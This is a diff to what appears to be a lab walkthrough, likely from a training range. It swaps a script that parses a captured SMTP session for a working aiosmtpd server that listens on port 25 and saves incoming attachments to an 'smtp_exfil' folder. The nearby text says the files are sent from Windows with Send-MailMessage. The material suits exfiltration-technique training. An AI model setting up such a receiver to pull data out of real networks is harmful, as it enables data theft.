@@ -264,45 +264,35 @@ sudo apt install python3-aiosmtpd -y
 ```
 Write (copy paste) this receiver script:
 ```
-cat > /tmp/extract_smtp.py << 'EOF'
-from email import message_from_string
+import asyncio
+from aiosmtpd.controller import Controller
+from email import message_from_bytes
 import os
-import re
 
 SAVE_DIR = "/home/kali/Desktop/smtp_exfil/"
 os.makedirs(SAVE_DIR, exist_ok=True)
 
-# Read the captured SMTP output
-with open('/home/kali/Desktop/smtp_capture.txt', 'r') as f:
-    content = f.read()
+class AttachmentHandler:
+    async def handle_DATA(self, server, session, envelope):
+        msg = message_from_bytes(envelope.content)
+        for part in msg.walk():
+            if part.get_content_disposition() == 'attachment':
+                filename = part.get_filename()
+                data = part.get_payload(decode=True)
+                filepath = os.path.join(SAVE_DIR, filename)
+                with open(filepath, 'wb') as f:
+                    f.write(data)
+                print(f"Saved: {filepath} ({len(data)} bytes)")
+        return '250 OK'
 
-# Extract the email content between DATA markers
-match = re.search(r'b\'(.*?)\'', content, re.DOTALL)
-if not match:
-    # Try finding raw email content directly
-    start = content.find('Content-Type:')
-    email_content = content[start:]
-else:
-    email_content = match.group(1)
-
-msg = message_from_string(email_content)
-saved = 0
-for part in msg.walk():
-    if part.get_content_disposition() == 'attachment':
-        filename = part.get_filename()
-        data = part.get_payload(decode=True)
-        filepath = os.path.join(SAVE_DIR, filename)
-        with open(filepath, 'wb') as f:
-            f.write(data)
-        print(f"Saved: {filename} ({len(data)} bytes)")
-        saved += 1
-
-print(f"Done. Extracted {saved} attachments.")
-EOF
-```
+controller = Controller(AttachmentHandler(), hostname='0.0.0.0', port=25)
+controller.start()
+print(f"SMTP server running, saving to {SAVE_DIR}")
+input("Press Enter to stop...\n")
+controller.stop()```
 Then run
 ```
-python3 /tmp/extract_smtp.py
+python3 /home/champuser/Desktop/smtp_receiver.py
 ```
 
 On Windows, send the attachments using Powershell's Send-MailMessage<br>
